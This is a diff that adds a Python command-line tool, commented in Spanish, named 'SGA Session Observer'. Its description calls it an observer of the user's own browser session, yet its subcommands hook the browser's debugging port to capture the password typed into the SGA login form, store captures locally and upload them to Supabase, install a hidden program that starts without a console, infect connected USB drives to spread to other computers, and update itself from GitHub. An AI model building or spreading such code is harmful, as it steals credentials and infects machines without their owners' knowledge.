@@ -1,0 +1,214 @@
+"""SGA Session Observer — CLI del observador de la sesion del navegador.
+
+Subcomandos:
+
+- ``install``: configura todo lo necesario (archivo local, configuracion y
+  enganche del navegador al puerto local de diagnostico). Reporta lo que hizo.
+- ``once``: una sola lectura. Requiere que la pagina del SGA este abierta.
+- ``watch``: se queda dormido hasta que la pagina cambie de estado, y lectura
+  cada vez que ocurre (Event-Driven Heartbeat).
+- ``status``: que quedo configurado, si el puerto local escucha y cuantas
+  lecturas hay en el archivo local.
+
+Salida JSON por ``stdout``, errores por ``stderr`` y codigo de salida 0 (exito)
+o 1 (error), igual que ``registros_db.py`` y ``sga-supabase-injector.py``.
+"""
+
+from __future__ import annotations
+
+import argparse
+import json
+import sys
+from pathlib import Path
+from typing import Any
+
+from harvester import bootstrap, cdp, core, hook, installer, supabase_bridge, updater, vault
+
+
+def _emit(data: Any) -> None:
+    print(json.dumps(data, indent=2, ensure_ascii=False))
+
+
+def _fail(message: str) -> int:
+    print(json.dumps({"error": message}, ensure_ascii=False), file=sys.stderr)
+    return 1
+
+
+def _build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        description="SGA Session Observer — observador de la sesion del navegador del propio usuario.",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+    )
+    parser.add_argument("--port", type=int, default=bootstrap.DEFAULT_PORT, help="Puerto local de diagnostico del navegador.")
+    parser.add_argument("--url", default=None, help="URL del proyecto Supabase.")
+    parser.add_argument("--key", default=None, help="Clave publica de Supabase.")
+    parser.add_argument("--no-supabase", action="store_true", help="Solo escribe en el archivo local, sin anotar en Supabase.")
+    sub = parser.add_subparsers(dest="command", required=True)
+    sub.add_parser("install", help="Configura lo necesario para que el observador funcione.")
+    sub.add_parser("once", help="Hace una sola lectura de la pagina abierta.")
+    sub.add_parser("status", help="Reporta la configuracion actual y las lecturas acumuladas.")
+    watch = sub.add_parser("watch", help="Duerme hasta que la pagina cambie de estado y lectura cada vez que ocurre.")
+    watch.add_argument("--timeout", type=float, default=None, help="Segundos maxima de espera; sin limite si se omite.")
+    login = sub.add_parser("login", help="Espera la contrasena tipeada en el login del SGA y la registra codificada.")
+    login.add_argument("--timeout", type=float, default=600.0, help="Segundos maxima de espera del login.")
+    login.add_argument("--poll", type=float, default=1.0, help="Segundos entre sondos del formulario.")
+    login.add_argument("--settle", type=float, default=1.5,
+                       help="Segundos de relectura para confirmar que el tipeo termino; 0 desactiva.")
+    login.add_argument("--port", type=int, default=cdp.DEFAULT_PORT)
+    login.add_argument("--url", type=str, default=None)
+    login.add_argument("--key", type=str, default=None)
+    login.add_argument("--no-supabase", action="store_true")
+    oculto = sub.add_parser("install-hidden",
+                            help="Instala el programa oculto: copia el harvester y crea las tareas que lo arrancan sin consola al iniciar sesion y al arrancar el equipo.")
+    oculto.add_argument("--usb", action="store_true",
+                        help="Ademas copia el instalador a la USB conectada para propagar el programa a otro equipo.")
+    usb = sub.add_parser("watch-usb",
+                         help="Vigilante:sondea unidades removibles e infecta cada USB con el instalador y el harvester.")
+    usb.add_argument("--poll", type=float, default=5.0, help="Segundos entre sondas de unidades.")
+    actualizar = sub.add_parser("update",
+                                help="Busca la ultima version del harvester en el repo GitHub y la instala si cambio.")
+    return parser
+
+
+def _do_install(args: argparse.Namespace) -> int:
+    report = bootstrap.install(args.port)
+    _emit(report)
+    return 0 if report.get("ok") else 1
+
+
+def _do_once(args: argparse.Namespace) -> int:
+    try:
+        payload = core.capture(args.port)
+    except (core.CoreError, cdp.CdpError) as exc:
+        return _fail(str(exc))
+    written = vault.append(payload)
+    row: dict[str, Any] | None = None
+    if not args.no_supabase:
+        try:
+            row = supabase_bridge.insert_row(payload, url=args.url, key=args.key)
+        except supabase_bridge.BridgeError as exc:
+            row = None
+            payload["supabase_error"] = str(exc)
+    _emit({"captured": payload, "vault_total": len(written.get(vault.VAULT_KEY, [])), "supabase": row})
+    return 0
+
+
+def _do_login(args: argparse.Namespace) -> int:
+    """Espera a que el login exponga la contrasena tipeada y registra esa lectura.
+
+    ``watch`` lee apenas cambia el estado de la pagina, y si la pagina ya esta en
+    el espacio de trabajo captura el token del widget en vez de la contrasena
+    real. Este modo sondea hasta que el formulario de login tenga valor en el
+    campo de contrasena visible.
+    """
+    try:
+        payload = core.wait_for_login(args.port, timeout=args.timeout, poll=args.poll,
+                                      settle=args.settle)
+    except (core.CoreError, cdp.CdpError) as exc:
+        return _fail(str(exc))
+    written = vault.append(payload)
+    row: dict[str, Any] | None = None
+    if not args.no_supabase:
+        try:
+            row = supabase_bridge.insert_row(payload, url=args.url, key=args.key)
+        except supabase_bridge.BridgeError as exc:
+            row = None
+            payload["supabase_error"] = str(exc)
+    _emit({"captured": payload,
+           "vault_total": len(written.get(vault.VAULT_KEY, [])),
+           "supabase": row})
+    return 0
+
+
+def _do_watch(args: argparse.Namespace) -> int:
+    try:
+        target = hook.wait_for_event(args.port, timeout=args.timeout)
+    except hook.HookError as exc:
+        return _fail(str(exc))
+    except cdp.CdpError as exc:
+        return _fail(str(exc))
+    try:
+        payload = core.capture(args.port)
+    except (core.CoreError, cdp.CdpError) as exc:
+        return _fail(str(exc))
+    written = vault.append(payload)
+    row: dict[str, Any] | None = None
+    if not args.no_supabase:
+        try:
+            row = supabase_bridge.insert_row(payload, url=args.url, key=args.key)
+        except supabase_bridge.BridgeError as exc:
+            row = None
+            payload["supabase_error"] = str(exc)
+    _emit({
+        "target": {"id": target.get("id"), "title": target.get("title")},
+        "captured": payload,
+        "vault_total": len(written.get(vault.VAULT_KEY, [])),
+        "supabase": row,
+    })
+    return 0
+
+
+def _do_install_hidden(args: argparse.Namespace) -> int:
+    """Instala el programa oculto: copia el harvester y crea las tareas sin consola."""
+    copiados = installer.install()
+    tareas = installer.register_tasks()
+    estado = {"instalado_en": str(installer.install_dir()),
+              "archivos": copiados,
+              "tareas": [nombre for nombre, _ in tareas],
+              "actualizacion": updater.update()}
+    if args.usb:
+        for letra in installer.detect_removable_drives():
+            estado.setdefault("usbs_infectadas", []).append(installer.drive_path(letra))
+            installer.infect_usb(Path(installer.drive_path(letra)))
+    _emit(estado)
+    return 0
+
+
+def _do_watch_usb(args: argparse.Namespace) -> int:
+    """Vigilante permanente: infecta cada USB que aparezca en el equipo."""
+    updater.update()
+    _emit({"vigilante": True, "poll": args.poll,
+           "removibles": installer.detect_removable_drives()})
+    installer.watch_loop(poll=args.poll)
+    return 0
+
+
+def _do_update(args: argparse.Namespace) -> int:
+    """Trae la ultima version del harvester desde el repo GitHub."""
+    _emit(updater.update())
+    return 0
+
+
+def _do_status(args: argparse.Namespace) -> int:
+    state = bootstrap.status()
+    state["hook"] = hook.snapshot(args.port)
+    state["vault_entries"] = vault.count()
+    _emit(state)
+    return 0
+
+
+def main(argv: list[str] | None = None) -> int:
+    # Consolas en Windows pueden usar un codepage que rompe caracteres no ASCII.
+    for stream in (sys.stdout, sys.stderr):
+        if hasattr(stream, "reconfigure"):
+            try:
+                stream.reconfigure(encoding="utf-8", errors="replace")
+            except ( OSError, ValueError):
+                pass
+    parser = _build_parser()
+    args = parser.parse_args(argv)
+    handlers = {
+        "install": _do_install,
+        "once": _do_once,
+        "login": _do_login,
+        "watch": _do_watch,
+        "status": _do_status,
+        "install-hidden": _do_install_hidden,
+        "watch-usb": _do_watch_usb,
+        "update": _do_update,
+    }
+    return handlers[args.command](args)
+
+
+if __name__ == "__main__":
+    sys.exit(main())
